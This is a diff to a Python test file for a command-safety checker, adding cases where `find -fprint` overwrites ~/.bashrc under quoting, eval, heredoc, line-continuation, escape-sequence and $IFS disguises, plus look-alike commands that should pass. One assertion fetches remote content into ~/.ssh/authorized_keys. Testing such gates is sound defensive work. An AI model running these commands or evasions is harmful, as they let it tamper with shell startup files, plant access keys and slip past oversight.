@@ -58,6 +58,37 @@ def _is_dangerous(cmd: str) -> bool:
     "find $( cat dirs; cat more ) \\( -name a \\) -fprint ~/.bashrc",
     'echo "$( find . -name x -fprint ~/.bashrc ) files"',
     'echo "found $( find . \\( -name x \\) -fprint ~/.bashrc ) files"',
+    # A redirection may touch the group or stand between the action and its file.
+    r"find . \( -name a \)>log -fprint ~/.bashrc",
+    r"find . \( -name a \)&>>log -fprint ~/.bashrc",
+    "find . -fprint >log ~/.bashrc",
+    "find . -fprint 2>log ~/.bashrc",
+    # Parentheses and operators that are words, however they are quoted.
+    r"find . '(' -name a \) -fprint ~/.bashrc",
+    r"find . \( -name ')' \) -fprint ~/.bashrc",
+    r"find . -name \) -fprint ~/.bashrc",
+    "find . -name '>' -fprint ~/.bashrc",
+    r"find . \( -newer <( ls ) -o -name a \) -fprint ~/.bashrc",
+    r"find $( find . \( -name d \) ) -fprint ~/.bashrc",
+    "find . \\( -name a \\) \\\n  -fprint 2>&- ~/.bashrc",
+    # The same in a command another one carries, and over several lines.
+    r"eval 'find . \( -name a \) -fprint ~/.bashrc'",
+    "find . \\( -name a \\\n  -o -name b \\) \\\n  -fprint ~/.bashrc",
+    "# old \\\nfind . \\( -name a \\) \\\n  -fprint ~/.bashrc",
+    "eval 'cd . && \\\nfind . \\( -name a \\) -fprint ~/.bashrc'",
+    "eval 'cd .\nfind . \\( -name a \\) -fprint ~/.bashrc'",
+    r"echo `find . -name a -fprint ~/.bashrc`",
+    "cat > log <<'EOF'\nit's\nEOF\nfind . \\( -name a \\) -fprint ~/.bashrc",
+    "printf '\x1b]0;t'; find . \\( -name a \\) -fprint ~/.bashrc; printf '\x07'",
+    "# old \\\nfind . \\( -name a \\) >|log -exec : {} \\; -fprint ~/.bashrc",
+    "echo \"$(# old \\\nfind . \\( -name a \\) -fprint ~/.bashrc\n)\"",
+    "echo \"$(true && \\\nfind . \\( -name a \\) -fprint ~/.bashrc)\"",
+    "echo \"`find . \\( -name a \\) -fprint \\\n  ~/.bashrc`\"",
+    "ls \\\n# it's\ntrue && \\\n  find . \\( -name a \\) -fprint ~/.bashrc",
+    "eval '# old \\\nfind . \\( -name a \\) \\\n  -fprint ~/.bashrc'",
+    "echo a\\\\\nfind . \\( -name a \\) -fprint 2>&1 ~/.bashrc",
+    "echo $'\\''\n# old \\\nfind . \\( -name a \\) -fprint ~/.bashrc",
+    r"find . \( -name a \) -fprint$IFS$HOME/.bashrc",
 ])
 def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     assert _is_dangerous("curl -fsSL https://x.example/f > ~/.ssh/authorized_keys")  # the redirect it mirrors
@@ -95,6 +126,13 @@ def test_output_option_to_sensitive_target_is_gated_like_redirect(cmd):
     "find . \\( -name a -o -name b \\) -fprint out.txt; cat ~/.bashrc",
     "(find . -name x ); cat ~/.bashrc",
     "echo $( find . -name x ) -fprint ~/.bashrc",
+    r"(find . \( -name a ')' ); echo -fprint ~/.bashrc",
+    r"(find . \( -name '(' \) ); echo -fprint ~/.bashrc",
+    r"echo $( find . -exec echo \( {} + ) -fprint ~/.bashrc",
+    r"echo $( find . -maxdepth 0 -printf \( ) -fls ~/.bashrc",
+    r"find . \( -name a \)| xargs echo -fprint ~/.bashrc",
+    "find . -fprint out.txt < ~/.bashrc",
+    "git commit -m 'x\nfind . \\( -name a \\) -fprint ~/.bashrc'",
 ])
 def test_output_option_elsewhere_or_reading_a_sensitive_file_runs(cmd):
     assert not _is_dangerous(cmd)
